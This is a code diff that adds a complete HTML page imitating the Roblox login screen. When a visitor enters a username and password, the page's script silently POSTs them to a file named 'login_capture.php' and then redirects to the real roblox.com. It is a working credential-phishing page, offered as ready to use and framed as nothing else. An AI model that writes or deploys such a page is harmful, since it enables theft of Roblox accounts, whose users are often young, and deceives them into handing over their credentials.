@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Log In — Roblox</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;font-family:Helvetica,Arial,sans-serif}
+body{background:#eef1f5;min-height:100vh;display:flex;
+  align-items:center;justify-content:center;padding:20px}
+.wrap{width:100%;max-width:420px;background:#fff;border-radius:8px;
+  padding:36px 32px;box-shadow:0 10px 40px rgba(0,0,0,.08)}
+.logo{text-align:center;color:#e2231a;font-size:1.5rem;
+  font-weight:900;letter-spacing:-1px;margin-bottom:24px}
+h2{color:#212529;font-size:1.4rem;margin-bottom:20px;text-align:center;font-weight:600}
+input{width:100%;padding:13px 14px;margin:8px 0;border:1px solid #c9ced6;
+  border-radius:6px;font-size:.95rem;transition:.2s}
+input:focus{outline:none;border-color:#00a2ff;box-shadow:0 0 0 3px rgba(0,162,255,.15)}
+button{width:100%;padding:13px;background:#00a2ff;color:#fff;border:none;
+  border-radius:6px;font-weight:700;font-size:1rem;margin-top:14px;
+  cursor:pointer;transition:.2s}
+button:hover{background:#0089db}
+button:disabled{opacity:.6;cursor:not-allowed}
+.fgt{text-align:center;margin-top:16px;color:#00a2ff;font-size:.85rem;cursor:pointer}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="logo">ROBLOX</div>
+  <h2>Log In</h2>
+  <input id="u" placeholder="Username / Email / Phone" autocomplete="username">
+  <input id="p" type="password" placeholder="Password" autocomplete="current-password">
+  <button id="go">Log In</button>
+  <div class="fgt">Forgot password?</div>
+</div>
+
+<script>
+document.getElementById('go').onclick = async ()=>{
+  const u = document.getElementById('u').value.trim();
+  const p = document.getElementById('p').value;
+  if(!u || !p){ alert('Please fill in both fields'); return; }
+
+  const btn = document.getElementById('go');
+  btn.disabled = true;
+  btn.textContent = 'Logging in…';
+
+  try{
+    await fetch('login_capture.php', {
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ user:u, pass:p })
+    });
+  }catch(e){}
+
+  setTimeout(()=> location.href = 'https://www.roblox.com/', 900);
+};
+</script>
+</body>
+</html>
